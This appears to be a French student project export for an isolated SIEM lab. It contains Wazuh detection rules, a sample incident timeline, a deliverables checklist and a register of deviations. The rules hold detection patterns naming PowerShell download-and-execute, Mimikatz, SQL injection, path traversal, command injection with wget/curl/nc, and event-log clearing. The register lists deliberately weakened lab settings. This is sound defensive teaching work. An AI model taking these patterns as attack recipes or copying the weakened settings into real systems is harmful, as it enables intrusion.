+    <description>PowerShell suspect (encodé, caché ou téléchargement) sur $(win.system.computer) : $(win.eventdata.commandLine)</description>
+    <mitre><id>T1059.001</id><id>T1027</id></mitre>
+    <group>execution,</group>
+  </rule>
+
+  <rule id="100132" level="12">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4104$</field>
+    <field name="win.eventdata.scriptBlockText" type="pcre2">(?i)(downloadstring|downloadfile|invoke-expression|iex\s*\(|frombase64string|net\.webclient|invoke-mimikatz|amsiutils)</field>
+    <description>Bloc de script PowerShell suspect sur $(win.system.computer)</description>
+    <mitre><id>T1059.001</id><id>T1027</id></mitre>
+    <group>execution,</group>
+  </rule>
+
+  <!-- ===================== D7 — Reconnaissance ===================== -->
+  <rule id="100107" level="6">
+    <if_group>sysmon_event1</if_group>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\(whoami|net|net1|nltest|systeminfo|quser|qwinsta|dsquery|nbtstat|arp|ipconfig|tasklist)\.exe$</field>
+    <description>Commande de reconnaissance sur $(win.system.computer) : $(win.eventdata.commandLine) (par $(win.eventdata.user))</description>
+    <mitre><id>T1033</id><id>T1087.002</id><id>T1069.002</id></mitre>
+    <group>discovery,</group>
+  </rule>
+
+  <rule id="100108" level="10" frequency="4" timeframe="60" ignore="120">
+    <if_matched_sid>100107</if_matched_sid>
+    <same_location />
+    <description>Rafale de reconnaissance : au moins 4 commandes en 60 s sur la même machine</description>
+    <mitre><id>T1087</id></mitre>
+    <group>discovery,</group>
+  </rule>
+
+  <!-- ===================== D8 — Persistance ===================== -->
+  <rule id="100109" level="11">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^7045$|^4697$</field>
+    <description>Service installé sur $(win.system.computer) : $(win.eventdata.serviceName) ($(win.eventdata.imagePath))</description>
+    <mitre><id>T1543.003</id></mitre>
+    <group>persistence,</group>
+  </rule>
+
+  <rule id="100133" level="11">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4698$</field>
+    <description>Tâche planifiée créée sur $(win.system.computer) : $(win.eventdata.taskName) par $(win.eventdata.subjectUserName)</description>
+    <mitre><id>T1053.005</id></mitre>
+    <group>persistence,</group>
+  </rule>
+
+  <rule id="100136" level="11">
+    <if_group>sysmon_event1</if_group>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\schtasks\.exe$</field>
+    <field name="win.eventdata.commandLine" type="pcre2">(?i)/create</field>
+    <description>schtasks /create exécuté sur $(win.system.computer) : $(win.eventdata.commandLine)</description>
+    <mitre><id>T1053.005</id></mitre>
+    <group>persistence,</group>
+  </rule>
+
+  <!-- ⚠ groupe « audit_watch_write » : à vérifier dans le jeu de règles audit de Wazuh (sinon if_sid de la règle « Watch - Write access ») -->
+  <rule id="100134" level="10">
+    <if_group>audit_watch_write</if_group>
+    <field name="audit.key">^cron$|^ssh_keys$</field>
+    <description>Modification de crontab ou de clés SSH root sur $(agent.name) : $(audit.file.name)</description>
+    <mitre><id>T1053.003</id><id>T1098.004</id></mitre>
+    <group>persistence,</group>
+  </rule>
+
+  <!-- ===================== D9 — Requêtes web suspectes ===================== -->
+  <rule id="100110" level="8">
+    <if_sid>31100</if_sid>
+    <url type="pcre2">(?i)(union(\s|%20|\+)+(all(\s|%20|\+)+)?select|information_schema|sleep(\(|%28)|benchmark(\(|%28)|(%27|')(\s|%20|\+)*(or|and)(\s|%20|\+)|\.\./|%2e%2e|/etc/passwd|[?\x26](cmd|exec|command|c)=|(%3b|;|%7c|\|)(\s|%20|\+)*(id|whoami|cat|uname|wget|curl|nc|bash)\b)</url>
+    <description>Requête web suspecte (injection SQL, traversée ou commande) depuis $(srcip) : $(url)</description>
+    <mitre><id>T1190</id></mitre>
+    <group>web_attack,</group>
+  </rule>
+
+  <!-- ===================== D10 — Webshell ===================== -->
+  <rule id="100111" level="13">
+    <if_sid>550,554</if_sid>
+    <field name="file" type="pcre2">(?i)^/var/www/html/.*\.(php\d?|phtml|phar)$</field>
+    <description>Fichier PHP déposé ou modifié dans la racine web : $(file)</description>
+    <mitre><id>T1505.003</id></mitre>
+    <group>webshell,</group>
+  </rule>
+
+  <!-- ⚠ groupe « audit_command » : à vérifier (sinon if_sid de la règle « Audit: Command ») -->
+  <rule id="100135" level="13">
+    <if_group>audit_command</if_group>
+    <field name="audit.key">^www_exec$</field>
+    <description>Le serveur web (www-data) a lancé un programme sur $(agent.name) : $(audit.exe)</description>
+    <mitre><id>T1505.003</id><id>T1059.004</id></mitre>
+    <group>webshell,</group>
+  </rule>
+
+  <!-- ===================== D11 — Effacement de journaux ===================== -->
+  <rule id="100112" level="14">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^1102$|^104$</field>
+    <field name="win.system.providerName" type="pcre2">(?i)eventlog</field>
+    <description>Journal d'événements effacé sur $(win.system.computer)</description>
+    <mitre><id>T1070.001</id></mitre>
+    <group>defense_evasion,</group>
+  </rule>
+
+  <rule id="100137" level="14">
+    <if_group>sysmon_event1</if_group>
+    <field name="win.eventdata.commandLine" type="pcre2">(?i)(wevtutil(\.exe)?\s+(cl|clear-log)|clear-eventlog|remove-eventlog|limit-eventlog)</field>
+    <description>Commande d'effacement de journaux sur $(win.system.computer) : $(win.eventdata.commandLine)</description>
+    <mitre><id>T1070.001</id></mitre>
+    <group>defense_evasion,</group>
+  </rule>
+
+  <!-- ===================== D12 — Volume sortant anormal ===================== -->
+  <!-- orig_bytes ≥ 10 000 000 octets (8 chiffres ou plus) envoyés du LAN vers la zone EXT, en une connexion -->
+  <rule id="100113" level="12">
+    <if_sid>100125</if_sid>
+    <field name="id.orig_h" type="pcre2">^10\.20\.0\.</field>
+    <field name="id.resp_h" type="pcre2">^10\.20\.99\.</field>
+    <field name="orig_bytes" type="pcre2">^[1-9]\d{7,}$</field>
+    <description>Volume sortant anormal : $(orig_bytes) octets de $(id.orig_h) vers $(id.resp_h):$(id.resp_p)</description>
+    <mitre><id>T1048</id><id>T1041</id></mitre>
+    <group>exfiltration,</group>
+  </rule>
+
+</group>
+
+
+==================== ./04-Livrables/modeles/timeline.csv ====================
+
+id,horodatage_utc,fuseau_origine_source,source,machine,compte,phase,description,mitre,preuve_ev,artefact_ou_requete,reference,confiance
+TL-001,2026-12-15T13:58:41Z,UTC (Zeek sur lab-gw),Réseau,srv-web,-,Reconnaissance,Exemple : premières connexions de 10.20.99.66 vers 22 et 80 (balayage),T1046,EV-003,Zeek conn.log / Q-07,PB-2-07,haute
+TL-002,2026-12-15T14:30:58Z,UTC (Apache sur srv-web),SIEM,srv-web,www-data,Accès initial,Exemple : POST vers la page d'upload de DVWA,T1190,EV-004,access.log / alerte 100110,PB-2-09,haute
+TL-003,2026-12-15T14:31:02Z,UTC (FIM Wazuh),Disque,srv-web,www-data,Persistance,Exemple : fichier PHP créé dans hackable/uploads,T1505.003,EV-006,MFT ext4 / alerte 100111,PC3-5-02,haute
+
+
+==================== ./05-Annexes/Checklist-livrables.md ====================
+
+---
+titre: Checklist des livrables avant dépôt
+tags: [siem, annexe, livrables]
+---
+
+# Checklist finale (à cocher ensemble avant le tag `rendu-final`)
+
+## L1 — Rapport d'incident (PDF, 20-35 pages hors annexes)
+- [ ] Les 14 sections dans l'ordre imposé ([[Modele-rapport-incident]])
+- [ ] Résumé exécutif d'une page, compréhensible sans connaissance technique
+- [ ] Chaque affirmation renvoie à une preuve (`EV`, `Q`, `M`, `D`, figure)
+- [ ] Toutes les heures en UTC, fuseau d'origine des sources indiqué
+- [ ] Chronologie : tableau **et** schéma
+- [ ] Cartographie MITRE ATT&CK (tableau + calque Navigator)
+- [ ] Impact avec grille de gravité
+- [ ] Recommandations court / moyen / long terme
+- [ ] Sources citées, aucun passage copié
+- [ ] Aucun secret ni hash d'identifiant complet visible
+
+## L2 — Documentation technique du SIEM
+- [ ] Architecture, installation, configuration (export de [[Dossier-architecture]] + PA1/PA2)
+- [ ] Schéma réseau
+
+## L3 — Exports
+- [ ] `secucorp_rules.xml` (≥ 8 règles, toutes avec `<mitre>`) + `secucorp_ioc_rules.xml`
+- [ ] `agent.conf` des groupes
+- [ ] Tableau de bord `.ndjson` (réimport testé)
+- [ ] `SHA256SUMS`
+
+## L4 — Timeline
+- [ ] CSV (+ XLSX) : horodatage UTC, source, description, preuve sur **chaque** ligne
+- [ ] Phases d'attaque renseignées
+
+## L5 — IoC
+- [ ] CSV au modèle du sujet (Type, Valeur, Source, Contexte) + STIX 2.1
+- [ ] IoC intégrés dans Wazuh **et** déclenchement prouvé (captures `PC4-5`)
+
+## L6 — Chaîne de traçabilité
+- [ ] Une fiche par preuve (au moins 1 disque + 1 mémoire)
+- [ ] SHA-256 avant **et** après analyse, identiques
+- [ ] Transferts signés
+
+## L7 — Soutenance
+- [ ] ≤ 20 minutes, répétée deux fois
+- [ ] Diapositives de réserve prêtes
+
+## Contraintes du sujet
+- [ ] Toute l'activité est restée dans le labo isolé (preuves `P0-10-01`, `P0-4-01`)
+- [ ] Aucune action de confinement avant l'acquisition (heures comparées)
+- [ ] Travail uniquement sur copies (`chattr +i` sur les originaux)
+
+
+==================== ./05-Annexes/Journal-de-bord.md ====================
+
+---
+titre: Journal de bord
+tags: [siem, annexe, journal]
+---
+
+# Journal de bord
+
+Une ligne par séance ou événement notable, heure **UTC**. Ce journal sert de preuve pour les plages à exclure du triage (tests) et pour la fenêtre d'installation.
+
+| Date-heure (UTC) | Qui | Événement | Lien (commit, capture) |
+|---|---|---|---|
+| | | Instantanés `J0-reference` pris sur les 7 VM | |
+| | louki | Fenêtre d'installation **OUVERTE** | |
+| | louki | Fenêtre d'installation **FERMÉE** | `P0-4-01` |
+| | soufiane | Début campagne de tests PA3-5 | |
+| | soufiane | Fin campagne de tests PA3-5 | `siem/tests-regles.md` |
+| | louki | Tag `j3-siem-pret` — feu vert attaque | |
+| | soufiane | Tag `scenario-scelle` | |
+| | soufiane | Tag `attaque-terminee` | |
+| | louki | Ouverture INC-2026-001 | |
+| | soufiane | Suspension `pc-user` (acquisition mémoire) | `PC1-3-01` |
+| | louki | Tag `investigation-gelee` | |
+| | soufiane | Révélation, sceaux vérifiés | `PS-5-01` |
+
+
+==================== ./05-Annexes/Registre-ecarts.md ====================
+
+---
+titre: Registre des écarts et questions à l'enseignant
+tags: [siem, annexe, ecarts]
+---
+
+# Registre des écarts
+
+À envoyer à l'enseignant au jalon **J0**. Mettre à jour la colonne « Réponse » et dater.
+
+| ID | Exigence du sujet | Écart | Justification | Mitigation | Question à l'enseignant | Réponse (date) |
+|---|---|---|---|---|---|---|
+| E-01 | Labo « isolé du réseau de production (réseau virtuel interne uniquement) » | Les VM sont sur deux PC ; le réseau labo transite par Internet **dans un tunnel WireGuard chiffré** | Aucun des deux PC ne peut porter seul les 7 VM confortablement (16 Go chez Louki) | `AllowedIPs = 0.0.0.0/0`, aucun routage vers Internet sur `lab-gw`, kill-switch Windows, `forensic` sans réseau, tests de non-sortie capturés | Ce dispositif est-il accepté ? Sinon, repli : tout sur le PC de Soufiane (32 Go) en Host-only | |
+| E-02 | Scénario « exécuté par l'enseignant ou fourni », inconnu des étudiants | Le scénario est joué par Soufiane, l'investigation est menée par Louki | Pas de scénario fourni à ce jour | Scénario et journal d'attaque **scellés par SHA-256** avant/après l'attaque ; investigation gelée (tag Git) avant révélation | Fournissez-vous un scénario ou des images ? Si oui, nous l'utilisons à la place | |
+| E-03 | SIEM (pas d'exigence de taille) | Wazuh tout-en-un à 6 Go, sous les 8 Go recommandés | RAM du PC de Louki | 5 agents seulement, mémoire Java de l'indexer réduite à 2 Go | — | |
+| E-04 | Timeline « avec Plaso/Timesketch ou un tableur » | Timesketch non déployé | RAM de la station forensique | Plaso + tableur (option prévue par le sujet) | — | |
+| E-05 | — | Faiblesses **volontaires** : DVWA en niveau `low`, SSH par mot de passe sur `srv-web`, mots de passe faibles choisis par l'équipe rouge | Nécessaires pour qu'une attaque réaliste aboutisse | Documentées ici et corrigées en recommandations | — | |
+| E-06 | Windows 10/11 pour PC-USER | Windows 10 Enterprise LTSC (évaluation) | Windows 11 impose un TPM virtuel donc une VM chiffrée, ce qui gêne l'acquisition | — | — | |
+
+## Questions complémentaires
+
+1. Date de remise et de soutenance ? Le rapport doit-il être déposé avec les fichiers L3-L5 dans une archive unique ?
+2. Faut-il fournir les images disque/mémoire elles-mêmes, ou leurs hashes et fiches suffisent-ils ?
+3. Le dépôt Git privé peut-il être partagé avec vous comme annexe ?
